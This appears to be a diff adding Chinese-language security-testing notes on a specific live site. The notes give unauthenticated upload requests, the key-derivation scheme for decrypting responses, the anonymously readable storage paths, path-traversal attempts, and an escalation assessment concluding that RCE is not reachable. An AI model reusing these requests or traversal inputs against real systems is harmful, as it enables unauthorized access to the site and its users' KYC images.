@@ -1,0 +1,34 @@
+关键请求样例：
+
+POST /hall/api/finance/certify/uploadpay HTTP/1.1
+Host: 9.v298.com
+siteCode: 2636
+Content-Type: multipart/form-data; boundary=X
+(无 token / 无 sign)
+
+--X
+Content-Disposition: form-data; name="uploadfile"; filename="zz.jpg"
+Content-Type: image/jpeg
+
+<JPEG>
+--X--
+
+→ 200 {"code":1,...}（encryptString，key=md5(T+md5(T))[2:18]）
+  解密: data.serverDir=pay/<36hex>.jpg, successLinks=[https://<bucket>.oss-accelerate.aliyuncs.com/pay/<36hex>.jpg]
+  匿名 GET = 200 image/jpeg（公开路径有图像转码：1908B→1018B）
+
+POST /hall/api/backstage/upload
+Headers: Upload-Business-Id: KYC_HIP / claim / publicityPlaza
+         Image-Validation-Mode: loose
+         (无 token / 无 sign)
+字段 uploadfile=<JPEG>
+
+→ KYC_HIP: url={$WG_BUCKET_SITE$}/siteadmin/private/kyc/hip/<32hex>.jpg?x-oss-credential=LTAI...&x-oss-signature=...
+   签名 GET=200 且 md5 与上传一致（原字节）；去签名=403 AccessDenied；篡改 key 保签名=403 SignatureDoesNotMatch
+→ claim: url=https://<bucket>/claim/upload/<useridx>_<ts>.<ext>（公开匿名 GET 200）
+→ publicityPlaza: url={$WG_BUCKET_SITE$}/publicityplaza/upload/<useridx>_<ts>.<ext>（公开匿名 GET 200）
+
+对照：token=<随机UUID> → {"code":-1,"err_code":410099,"msg":"当前设备已被登出，请重新登录"}
+扩展名白名单：uploadpay=jpg/png；backstage/upload=jpg/png/jpeg/gif/webp/ico/mp4/mov/zip；html/svg/js/txt/pdf/xml/json=4112416
+路径控制：../、..\、a/x.png、%2f..%2f 均被忽略，服务端固定随机名
+提权结论：静态 OSS 无执行面，扩展名无 text/html，私有对象读需签名且签名与 key 绑定 → 不能转 RCE/后台会话
